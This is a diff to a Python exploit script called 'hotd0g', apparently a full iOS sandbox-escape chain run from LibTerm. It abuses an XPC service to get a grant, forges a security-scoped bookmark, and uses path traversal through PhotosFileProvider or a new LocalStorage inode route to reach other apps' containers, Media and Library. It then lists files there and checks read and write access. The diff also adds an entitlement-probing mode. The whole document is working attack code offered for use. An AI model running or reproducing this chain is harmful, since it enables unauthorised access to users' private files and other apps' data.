@@ -1,10 +1,8 @@
 #!/usr/bin/env python3
 # hotd0g full chain for iOS / LibTerm.
-# v1.3: no NSXPCConnection + block (ctypes callbacks crash on iOS W^X).
-# Uses raw libxpc send_message_with_reply_sync + NSXPCEncoder/NSXPCDecoder.
-# Chain: encode NSInvocation -> raw XPC request -> decode reply NSInvocation
-#        -> hd_grant -> iCloud carrier -> forge 0x2070 -> Photos traversal.
+# v1.4: raw libxpc NSXPC wire + Library LocalStorage fid route + --probe.
 # Usage:  python3 hotd0g_full.py --version
+#         python3 hotd0g_full.py --probe
 #         python3 hotd0g_full.py [target]
 
 import ctypes
@@ -12,7 +10,7 @@ import os
 import sys
 import threading
 
-VERSION = "1.3"
+VERSION = "1.4"
 
 if len(sys.argv) > 1 and sys.argv[1] == "--version":
     print("hotd0g_full v" + VERSION)
@@ -98,6 +96,57 @@ log("[*] interface:", hex(iface or 0))
 if not iface:
     sys.exit("[!] interfaceWithProtocol is nil")
 
+if "--probe" in sys.argv[1:]:
+    try:
+        log("[*] uname:", os.uname())
+    except Exception as ex:
+        log("[!] uname:", repr(ex))
+    try:
+        NSProcessInfo = objc.objc_getClass(b"NSProcessInfo")
+        pi = msg(NSProcessInfo, "processInfo", c_void)
+        log("[*] OS:", cstr(msg(pi, "operatingSystemVersionString", c_void)))
+    except Exception as ex:
+        log("[!] OS version probe:", repr(ex))
+    try:
+        NSBundle = objc.objc_getClass(b"NSBundle")
+        mb = msg(NSBundle, "mainBundle", c_void)
+        log("[*] bundle:", cstr(msg(mb, "bundleIdentifier", c_void)),
+            cstr(msg(mb, "bundlePath", c_void)))
+    except Exception as ex:
+        log("[!] bundle probe:", repr(ex))
+    try:
+        CF = ctypes.CDLL("/System/Library/Frameworks/CoreFoundation.framework/CoreFoundation")
+        Sec = ctypes.CDLL("/System/Library/Frameworks/Security.framework/Security")
+        CF.CFStringCreateWithCString.restype = c_void
+        CF.CFStringCreateWithCString.argtypes = [c_void, ctypes.c_char_p, ctypes.c_uint32]
+        CF.CFCopyDescription.restype = c_void
+        CF.CFCopyDescription.argtypes = [c_void]
+        CF.CFStringGetCString.restype = ctypes.c_bool
+        CF.CFStringGetCString.argtypes = [c_void, ctypes.c_char_p, ctypes.c_long, ctypes.c_uint32]
+        Sec.SecTaskCreateFromSelf.restype = c_void
+        Sec.SecTaskCreateFromSelf.argtypes = [c_void]
+        Sec.SecTaskCopyValueForEntitlement.restype = c_void
+        Sec.SecTaskCopyValueForEntitlement.argtypes = [c_void, c_void, c_void]
+
+        def _cfs(s):
+            return CF.CFStringCreateWithCString(None, s.encode(), 0x08000100)
+
+        def _cftostr(ref):
+            d = CF.CFCopyDescription(ref)
+            buf = ctypes.create_string_buffer(8192)
+            CF.CFStringGetCString(d, buf, 8192, 0x08000100)
+            return buf.value.decode("utf-8", "replace")
+
+        t = Sec.SecTaskCreateFromSelf(None)
+        for key in ("com.apple.security.application-groups",
+                    "application-identifier",
+                    "com.apple.developer.team-identifier"):
+            v = Sec.SecTaskCopyValueForEntitlement(t, _cfs(key), None)
+            log("[*] entitlement %s = %s" % (key, _cftostr(v) if v else "nil"))
+    except Exception as ex:
+        log("[!] entitlement probe failed:", repr(ex))
+    sys.exit(0)
+
 # ---------- raw libxpc connection (no NSXPCConnection, no Python block) ----------
 libxpc = None
 for cand in (None, "/usr/lib/system/libxpc.dylib", "/usr/lib/libxpc.dylib"):
@@ -160,9 +209,7 @@ _seq = 0
 
 def rpc(selector, method_types, arg_objs, replysig, timeout=15):
     """Encode an NSInvocation with NSXPCEncoder, send it over raw libxpc,
-    get the reply synchronously, decode with NSXPCDecoder.
-    arg_objs: list of object pointers for the explicit arguments (None -> nil).
-    Returns the NSInvocation's argument array [block, arg1, ...] (pointers)."""
+    get the reply synchronously, decode with NSXPCDecoder."""
     global _seq
     ms = msg(NSMethodSignature, "signatureWithObjCTypes:", c_void,
              [ctypes.c_char_p], method_types.encode())
@@ -186,17 +233,15 @@ def rpc(selector, method_types, arg_objs, replysig, timeout=15):
     libxpc.xpc_dictionary_set_string(req, b"replysig", replysig.encode())
     log("[rpc] %s seq=%d (raw xpc)" % (selector, _seq))
 
-    tid = {"timer": None}
-
     def killed():
         log("[-] RPC TIMEOUT after %ss, exiting" % timeout)
         os._exit(98)
 
-    tid["timer"] = threading.Timer(timeout, killed)
-    tid["timer"].daemon = True
-    tid["timer"].start()
+    timer = threading.Timer(timeout, killed)
+    timer.daemon = True
+    timer.start()
     rep = libxpc.xpc_connection_send_message_with_reply_sync(conn, req)
-    tid["timer"].cancel()
+    timer.cancel()
 
     if not rep:
         log("[-] rpc: null reply")
@@ -425,7 +470,7 @@ def consume(scope):
     return h
 
 
-# ================= phase 1: control getVoiceShortcutsWithCompletion: =================
+# ================= phase 1: control =================
 log("\n===== STAGE 1: control getVoiceShortcutsWithCompletion: =====")
 args = rpc("getVoiceShortcutsWithCompletion:", "v24@0:8@?16", [None],
            'v24@?0@"NSArray"8@"NSError"16')
@@ -486,20 +531,34 @@ blob = parts[1]
 domain = parts[3]
 log("[*] blob length:", len(blob), " domain:", domain)
 
-# ================= phase 4: forge PhotosFileProvider traversal =================
+# ================= phase 4: forge bookmark for the target =================
 TARGET = sys.argv[1] if len(sys.argv) > 1 else "/private/var/mobile/Containers/Data/Application"
 MEDIA = "/private/var/mobile/Media"
 CONT = "/private/var/mobile/Containers"
-log("\n===== STAGE 4: forge + PhotosFileProvider traversal =====")
+LIB = "/private/var/mobile/Library"
+log("\n===== STAGE 4: forge target =====")
 log("target:", TARGET)
-if TARGET == MEDIA or TARGET.startswith(MEDIA + "/"):
-    item = "../../../../../Media" + TARGET[len(MEDIA):]
-elif TARGET.startswith(CONT + "/"):
-    item = "../../../../" + TARGET[len(CONT) + 1:]
-else:
-    sys.exit("[-] target must be under /private/var/mobile/Media or Containers")
 
-newfpid = "fp:/%s/com.apple.mobileslideshow.PhotosFileProvider//%s" % (blob, item)
+if TARGET == MEDIA or TARGET.startswith(MEDIA + "/"):
+    route = "photos"
+    item = "../../../../../Media" + TARGET[len(MEDIA):]
+    newfpid = "fp:/%s/com.apple.mobileslideshow.PhotosFileProvider//%s" % (blob, item)
+elif TARGET.startswith(CONT + "/"):
+    route = "photos"
+    item = "../../../../" + TARGET[len(CONT) + 1:]
+    newfpid = "fp:/%s/com.apple.mobileslideshow.PhotosFileProvider//%s" % (blob, item)
+elif TARGET == LIB or TARGET.startswith(LIB + "/"):
+    route = "localstorage-fid"
+    try:
+        ino = os.stat(TARGET).st_ino
+    except OSError as ex:
+        sys.exit("[-] cannot stat target for inode: %r" % (ex,))
+    log("[*] LocalStorage fid route, inode:", ino)
+    newfpid = "fp:/%s/com.apple.FileProvider.LocalStorage//fid=%d" % (blob, ino)
+else:
+    sys.exit("[-] target must be under /private/var/mobile/{Media,Containers,Library}")
+
+log("[*] route:", route)
 log("[*] forged fpid:", newfpid[:200])
 forged = bm_rebuild(cbytes, 0x2070, newfpid.encode("utf-8"), 0x0101)
 log("[*] forged bookmark:", len(forged), "bytes")
@@ -517,8 +576,9 @@ sc2, resolved2 = wrapper_scope(w2)
 log("[*] resolved url:", resolved2)
 log("[*] scope len:", msg(sc2, "length", ctypes.c_ulong) if sc2 else 0)
 h2 = consume(sc2)
-log("[*] after consume: exists=%s readable=%s listable=%s" % (
-    os.path.exists(TARGET), os.access(TARGET, os.R_OK), os.access(TARGET, os.X_OK)))
+log("[*] after consume: exists=%s readable=%s writable=%s listable=%s" % (
+    os.path.exists(TARGET), os.access(TARGET, os.R_OK),
+    os.access(TARGET, os.W_OK), os.access(TARGET, os.X_OK)))
 try:
     entries = os.listdir(TARGET)
     log("[+] LISTED", len(entries), "entries:", entries[:10])
